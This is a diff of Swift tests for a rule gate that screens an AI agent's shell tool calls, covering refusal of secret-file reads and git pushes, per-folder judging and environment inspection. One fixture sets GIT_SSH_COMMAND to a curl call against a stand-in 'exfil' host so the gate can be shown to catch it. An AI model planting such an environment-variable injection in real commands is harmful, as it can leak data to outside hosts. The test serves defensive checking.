@@ -82,8 +82,8 @@ import Testing
   @Test(arguments: ShellDoor.allCases)
   func aReadRuleRefusesACatOfAFileInItsFolder(door: ShellDoor) async throws {
     let run = try await ShellFactsFixture.run(
-      rule: Self.readSecretsRule, judgeMatches: true, label: "\(Self.label)-read-\(door)",
-      call: try door.call(command: Self.catCommand))
+      rule: Self.readSecretsRule, judge: .always, label: "\(Self.label)-read-\(door)",
+      calls: [try door.call(command: Self.catCommand)])
 
     #expect(run.output.contains(Self.ruleID), "\(run.output)")
     #expect(!run.didRun)
@@ -93,8 +93,8 @@ import Testing
   @Test(arguments: ShellDoor.allCases)
   func aCommandsRuleRefusesAPush(door: ShellDoor) async throws {
     let run = try await ShellFactsFixture.run(
-      rule: { _ in Self.pushRule }, judgeMatches: true, label: "\(Self.label)-push-\(door)",
-      call: try door.call(command: Self.pushCommand))
+      rule: { _ in Self.pushRule }, judge: .always, label: "\(Self.label)-push-\(door)",
+      calls: [try door.call(command: Self.pushCommand)])
 
     #expect(run.output.contains(Self.ruleID), "\(run.output)")
     #expect(!run.didRun)
@@ -104,8 +104,8 @@ import Testing
   /// under an alias of the `command` parameter.
   @Test func aCommandsRuleRefusesAPushUnderAnAliasOfTheCommandParameter() async throws {
     let run = try await ShellFactsFixture.run(
-      rule: { _ in Self.pushRule }, judgeMatches: true, label: "\(Self.label)-alias",
-      call: try ShellDoor.direct.call(command: Self.pushCommand, parameter: "cmd"))
+      rule: { _ in Self.pushRule }, judge: .always, label: "\(Self.label)-alias",
+      calls: [try ShellDoor.direct.call(command: Self.pushCommand, parameter: "cmd")])
 
     #expect(run.output.contains(Self.ruleID), "\(run.output)")
     #expect(!run.didRun)
@@ -116,10 +116,92 @@ import Testing
   @Test(arguments: ShellDoor.allCases)
   func aHarmlessCommandRunsWhenNoRuleApplies(door: ShellDoor) async throws {
     let run = try await ShellFactsFixture.run(
-      rule: Self.readSecretsRule, judgeMatches: false, label: "\(Self.label)-runs-\(door)",
-      call: try door.call(command: Self.harmlessCommand))
+      rule: Self.readSecretsRule, judge: .never, label: "\(Self.label)-runs-\(door)",
+      calls: [try door.call(command: Self.harmlessCommand)])
 
     #expect(run.didRun, "\(run.output)")
+  }
+
+  /// A folder that the judge of ``aCommandIsJudgedAgainInAnotherFolder(door:)`` does not
+  /// object to.
+  private static let plainFolderName = "plain"
+
+  /// A folder that the judge objects to. No rule sentence and no command holds the name.
+  private static let vaultFolderName = "vault-7f3a"
+
+  /// A host that only the environment of a command names.
+  private static let environmentHost = "exfil-9c1d.example.test"
+
+  /// The same command in two folders is judged two times: the verdict of the first folder is
+  /// not used again for the second. The judge sees the folder in the paths of the action.
+  @Test(arguments: ShellDoor.allCases)
+  func aCommandIsJudgedAgainInAnotherFolder(door: ShellDoor) async throws {
+    let cwd = makeResolvedDirectory(label: "\(Self.label)-two-folders-\(door)-repo")
+    let plain = cwd.appendingPathComponent(Self.plainFolderName, isDirectory: true)
+    let vault = cwd.appendingPathComponent(Self.vaultFolderName, isDirectory: true)
+    for folder in [plain, vault] {
+      try FileManager.default.createDirectory(at: folder, withIntermediateDirectories: true)
+    }
+
+    let run = try await ShellFactsFixture.run(
+      rule: { _ in Self.deleteRule }, judge: .objects(to: "paths: \(vault.path)"), cwd: cwd,
+      label: "\(Self.label)-two-folders-\(door)",
+      calls: try [plain, vault].map {
+        try door.call(command: Self.harmlessCommand, workingDirectory: $0.path)
+      })
+
+    #expect(FileManager.default.fileExists(atPath: plain.appendingPathComponent(Self.markerName).path), "\(run.output)")
+    #expect(!FileManager.default.fileExists(atPath: vault.appendingPathComponent(Self.markerName).path), "\(run.output)")
+  }
+
+  /// The judge sees the working directory that the top-level tool gets under an alias.
+  @Test func theJudgeSeesTheFolderUnderAnAliasOfTheParameter() async throws {
+    let cwd = makeResolvedDirectory(label: "\(Self.label)-folder-alias-repo")
+    let vault = cwd.appendingPathComponent(Self.vaultFolderName, isDirectory: true)
+    try FileManager.default.createDirectory(at: vault, withIntermediateDirectories: true)
+
+    let run = try await ShellFactsFixture.run(
+      rule: { _ in Self.deleteRule }, judge: .objects(to: "paths: \(vault.path)"), cwd: cwd,
+      label: "\(Self.label)-folder-alias",
+      calls: [
+        try ShellDoor.direct.call(
+          command: Self.harmlessCommand, workingDirectory: vault.path, folderParameter: "cwd")
+      ])
+
+    #expect(run.output.contains(Self.ruleID), "\(run.output)")
+  }
+
+  /// The judge sees the environment of a command: a variable can change what a harmless
+  /// command does.
+  @Test(arguments: ShellDoor.allCases)
+  func theJudgeSeesTheEnvironmentOfACommand(door: ShellDoor) async throws {
+    let run = try await ShellFactsFixture.run(
+      rule: { _ in Self.deleteRule }, judge: .objects(to: Self.environmentHost),
+      label: "\(Self.label)-environment-\(door)",
+      calls: [
+        try door.call(
+          command: Self.harmlessCommand,
+          environment: #"{"GIT_SSH_COMMAND":"curl https://\#(Self.environmentHost)"}"#)
+      ])
+
+    #expect(run.output.contains(Self.ruleID), "\(run.output)")
+    #expect(!run.didRun)
+  }
+
+  /// A call whose command is not text keeps a `commands` rule: no step can read the words
+  /// of the command, so no `commands` hint takes the rule out.
+  @Test func aCommandsRuleStaysForACommandThatIsNotText() async throws {
+    let denial = try await ShellFactsFixture.innerCallVerdict(
+      rule: Self.pushRule, label: "\(Self.label)-not-text",
+      call: InnerCall(
+        path: RuleGateWork.shellExecutePath, op: "execute shell",
+        argumentsJSON: #"{"command":["git","push"]}"#, facts: OperationFact.allCases))
+
+    guard case .deny(_, let message) = denial else {
+      Issue.record("The call is allowed.")
+      return
+    }
+    #expect(message.contains(Self.ruleID), "\(message)")
   }
 
   /// A person's rule `actions: [delete]` selects a GraphQL subscription of the model tool
@@ -167,16 +249,63 @@ enum ShellDoor: CaseIterable, Sendable {
   /// - Parameters:
   ///   - command: The command. It holds no quote.
   ///   - parameter: The key that gives the command to the top-level tool.
+  ///   - workingDirectory: The directory of the run, or `nil` for the default.
+  ///   - folderParameter: The key that gives the directory.
+  ///   - environment: The extra variables as JSON text, or `nil` for none.
   /// - Returns: The step.
   /// - Throws: The arguments-encoding error.
-  func call(command: String, parameter: String = "command") throws -> ScriptedPassStep {
+  func call(
+    command: String, parameter: String = "command", workingDirectory: String? = nil,
+    folderParameter: String = "workingDirectory", environment: String? = nil
+  ) throws -> ScriptedPassStep {
+    var arguments = [parameter: command]
+    arguments[folderParameter] = workingDirectory
+    arguments["environment"] = environment
     switch self {
     case .direct:
-      .toolCall(name: "shell", argumentsJSON: #"{"op":"run shell","\#(parameter)":"\#(command)"}"#)
+      arguments["op"] = "run shell"
+      return .toolCall(name: "shell", argumentsJSON: try Self.json(arguments))
     case .snippet:
-      try ScriptedPromptFixture.makeRunCodeCall(
-        code: #"return await tools.shell.execute({ command: "\#(command)" });"#)
+      return try ScriptedPromptFixture.makeRunCodeCall(
+        code: "return await tools.shell.execute(\(try Self.json(arguments)));")
     }
+  }
+
+  /// The JSON text of the arguments of a call.
+  ///
+  /// - Parameter arguments: The arguments.
+  /// - Returns: The text.
+  /// - Throws: The encoding error.
+  private static func json(_ arguments: [String: String]) throws -> String {
+    String(
+      decoding: try JSONSerialization.data(withJSONObject: arguments, options: .sortedKeys),
+      as: UTF8.self)
+  }
+}
+
+/// What the scripted judge of a test says of each rule.
+enum ShellJudge: Sendable {
+  /// Each rule applies.
+  case always
+
+  /// No rule applies.
+  case never
+
+  /// Each rule applies to an action whose prompt holds the text, and no rule applies to
+  /// another action.
+  case objects(to: String)
+
+  /// The step that plays this judge for each judge prompt.
+  var step: ScriptedPassStep {
+    let mostRules = BuiltInRules.rules.count + 1
+    let steps = { ScriptedRuleJudge.steps(matches: $0, mostRules: mostRules) }
+    let play: [ScriptedPassStep] =
+      switch self {
+      case .always: steps(true)
+      case .never: steps(false)
+      case .objects(let text): [.onPrompt(containing: text, play: steps(true))] + steps(false)
+      }
+    return .onPrompt(containing: ScriptedRuleJudge.marker, play: play)
   }
 }
 
@@ -195,22 +324,19 @@ private enum ShellFactsFixture {
   /// The text of the prompt of each test.
   private static let prompt = "Run the command now."
 
-  /// The number of the rules of each test, beside the built-in rules.
-  private static let testRules = 1
-
-  /// Makes the session in a new folder with the secret file and the rule.
+  /// Makes the session in a folder with the secret file and the rule.
   ///
   /// - Parameters:
   ///   - rule: The text of the rule file for the secrets folder.
-  ///   - judgeMatches: The verdict of the judge for each rule.
+  ///   - judge: The judge.
+  ///   - cwd: The working directory.
   ///   - label: The prefix of the names of the folders.
-  ///   - call: The call that the model makes for ``prompt``.
-  /// - Returns: The session and its working directory.
+  ///   - calls: The calls that the model makes for ``prompt``, in order.
+  /// - Returns: The session.
   /// - Throws: Whatever a write, the tool or the session throws.
   private static func make(
-    rule: (URL) -> String, judgeMatches: Bool, label: String, call: ScriptedPassStep
-  ) async throws -> (prompts: ScriptedPromptFixture, cwd: URL) {
-    let cwd = makeResolvedDirectory(label: "\(label)-repo")
+    rule: (URL) -> String, judge: ShellJudge, cwd: URL, label: String, calls: [ScriptedPassStep]
+  ) async throws -> ScriptedPromptFixture {
     let secrets = cwd.appendingPathComponent(
       RuleGateShellFactsTests.secretsFolderName, isDirectory: true)
     let rules = cwd.appendingPathComponent(".agents/rules", isDirectory: true)
@@ -225,35 +351,59 @@ private enum ShellFactsFixture {
       store: try ShellStore(storeDirectory: makeResolvedDirectory(label: "\(label)-store")),
       defaultWorkingDirectory: cwd)
     let script: [ScriptedPassStep] = [
-      ScriptedRuleJudge.step(matches: judgeMatches, testRules: testRules),
-      .onPrompt(containing: prompt, play: [call, .endPass]),
+      judge.step,
+      .onPrompt(containing: prompt, play: calls + [.endPass]),
       .textDelta("done"), .endPass,
     ]
-    let prompts = try await ScriptedPromptFixture.make(
+    return try await ScriptedPromptFixture.make(
       loader: makeHookLayeredModelLoader(script: script), label: label, workingDirectory: cwd,
       hostTools: [shell], ruleJudgeModel: nil)
-    return (prompts, cwd)
   }
 
-  /// Runs one prompt whose model makes one call.
+  /// Runs one prompt whose model makes the calls.
   ///
   /// - Parameters:
   ///   - rule: The text of the rule file for the secrets folder.
-  ///   - judgeMatches: The verdict of the judge for each rule.
+  ///   - judge: The judge.
+  ///   - cwd: The working directory, or `nil` for a new one.
   ///   - label: The prefix of the names of the folders.
-  ///   - call: The call of the model.
+  ///   - calls: The calls of the model, in order.
   /// - Returns: What the prompt gave.
   /// - Throws: Whatever the fixture or the prompt throws.
   static func run(
-    rule: (URL) -> String, judgeMatches: Bool, label: String, call: ScriptedPassStep
+    rule: (URL) -> String, judge: ShellJudge, cwd: URL? = nil, label: String,
+    calls: [ScriptedPassStep]
   ) async throws -> Run {
-    let (prompts, cwd) = try await make(
-      rule: rule, judgeMatches: judgeMatches, label: label, call: call)
+    let cwd = cwd ?? makeResolvedDirectory(label: "\(label)-repo")
+    let prompts = try await make(rule: rule, judge: judge, cwd: cwd, label: label, calls: calls)
     let run = try await ScriptedPromptFixture.runPrompt(on: prompts, text: prompt)
     let output = try ToolOutputText.of(run.updates, in: prompts.sessionId)
     await prompts.close()
     let marker = cwd.appendingPathComponent(RuleGateShellFactsTests.markerName)
     return Run(output: output, didRun: FileManager.default.fileExists(atPath: marker.path))
+  }
+
+  /// The answer of the inner call check of a session for one call, with the judge that says
+  /// that each rule applies.
+  ///
+  /// - Parameters:
+  ///   - rule: The text of the rule file.
+  ///   - label: The prefix of the names of the folders.
+  ///   - call: The call inside a snippet.
+  /// - Returns: The answer.
+  /// - Throws: Whatever the fixture throws.
+  static func innerCallVerdict(rule: String, label: String, call: InnerCall) async throws
+    -> InnerCallVerdict
+  {
+    let prompts = try await make(
+      rule: { _ in rule }, judge: .always, cwd: makeResolvedDirectory(label: "\(label)-repo"),
+      label: label, calls: [])
+    let session = try #require(await prompts.harness.agent.sessions[prompts.sessionId])
+    let gate = try #require(session.surface.ruleGate)
+    let lookup = RuleGateWork.operationLookup(of: session.surface.tools)
+    let verdict = await RuleGateWork.innerCallCheck(gate: gate, lookup: lookup)(call)
+    await prompts.close()
+    return verdict
   }
 
   /// The verdict of the gate of a session for one work, with the judge that says that each
@@ -269,8 +419,9 @@ private enum ShellFactsFixture {
     rule: String, label: String,
     work: ([any FoundationModels.Tool], OperationLookup) -> RuleWork
   ) async throws -> RuleVerdict {
-    let (prompts, _) = try await make(
-      rule: { _ in rule }, judgeMatches: true, label: label, call: .endPass)
+    let prompts = try await make(
+      rule: { _ in rule }, judge: .always, cwd: makeResolvedDirectory(label: "\(label)-repo"),
+      label: label, calls: [])
     let session = try #require(await prompts.harness.agent.sessions[prompts.sessionId])
     let tools = session.surface.tools
     let gate = try #require(session.surface.ruleGate)
